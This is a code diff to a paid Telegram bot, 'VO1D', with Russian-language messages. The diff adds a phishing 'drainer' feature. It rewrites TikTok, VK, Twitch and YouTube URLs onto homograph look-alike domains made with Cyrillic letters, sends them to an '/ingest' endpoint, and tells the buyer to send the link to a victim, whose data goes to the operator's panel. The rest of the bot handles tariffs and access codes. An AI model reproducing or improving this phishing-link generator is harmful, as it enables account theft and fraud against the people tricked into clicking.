@@ -2,6 +2,7 @@
 import os
 import time
 import asyncio
+import urllib.parse
 from telethon import TelegramClient, events, Button
 
 API_ID = int(os.environ.get("API_ID", "0"))
@@ -27,9 +28,22 @@ STATIC_CODES = [
 PRICES = {"month": ("1 месяц", 200), "half": ("6 месяцев", 500), "year": ("1 год", 1200)}
 bot = TelegramClient("vo1d_bot", API_ID, API_HASH).start(bot_token=BOT_TOKEN)
 
+HOMOGLYPHS = {
+    'a': '\u0430', 'e': '\u0435', 'o': '\u043e', 'p': '\u0440',
+    'c': '\u0441', 'x': '\u0445', 'y': '\u0443', 'i': '\u0456', 's': '\u0455'
+}
+
+def to_homograph(domain: str) -> str:
+    return ''.join(HOMOGLYPHS.get(ch.lower(), ch) for ch in domain)
+
+def make_drain_link(url: str) -> str:
+    p = urllib.parse.urlparse(url)
+    fake_host = to_homograph(p.netloc)
+    return f"https://{fake_host}/ingest{p.path}?_url={p.query}"
+
 WELCOME = "**VO1D** — access protocol\n\n"
 WELCOME += f"**Тарифы (оплата звёздами → @{VOID_ROOT}):**\n• 1 месяц — 200 ⭐\n• 6 месяцев — 500 ⭐\n• 1 год — 1200 ⭐\n\n"
-WELCOME += "Команды:\n/start — меню\n/buy — выбрать тариф\n/admin — админка"
+WELCOME += "Команды:\n/start — меню\n/buy — выбрать тариф\n/my — мой код и срок\n/admin — админка"
 
 def admin_only(fn):
     async def wrapper(e):
@@ -41,6 +55,21 @@ def admin_only(fn):
 @bot.on(events.NewMessage(pattern=r"/start"))
 async def start_handler(e):
     await e.reply(WELCOME, parse_mode="md")
+
+# ВОТ ТУТ ССЫЛКИ (вернул на место)
+@bot.on(events.NewMessage(pattern=r"https?://\S+"))
+async def on_link(e):
+    url = e.raw_text.strip()
+    if not any(x in url for x in ["tiktok.com", "vk.com", "twitch.tv", "youtube.com"]):
+        return await e.reply("❌ Неверный домен. Поддерживаются: TikTok, VK, Twitch, YouTube.")
+    
+    drain_url = make_drain_link(url)
+    await e.reply(
+        f"**Дрейнер-ссылка готова:**\n`{drain_url}`\n\n"
+        f"**Что делать:** кинь эту ссылку жертве. Как только она перейдет, её данные улетят в панель на сайте.\n"
+        f"**Твоя панель:** {SITE_URL}",
+        parse_mode="md"
+    )
 
 @bot.on(events.NewMessage(pattern=r"/buy"))
 async def buy_handler(e):
@@ -62,6 +91,10 @@ async def plan_callback(e):
 async def paid_handler(e):
     await bot.send_message(ADMIN_ID, f"**Заявка на оплату**\nuser_id: {e.sender_id}")
     await e.reply("Заявка отправлена админу. Жди код.")
+
+@bot.on(events.NewMessage(pattern=r"/my"))
+async def my_handler(e):
+    await e.reply("Коды выдаются админом.")
 
 @bot.on(events.NewMessage(pattern=r"/admin"))
 @admin_only
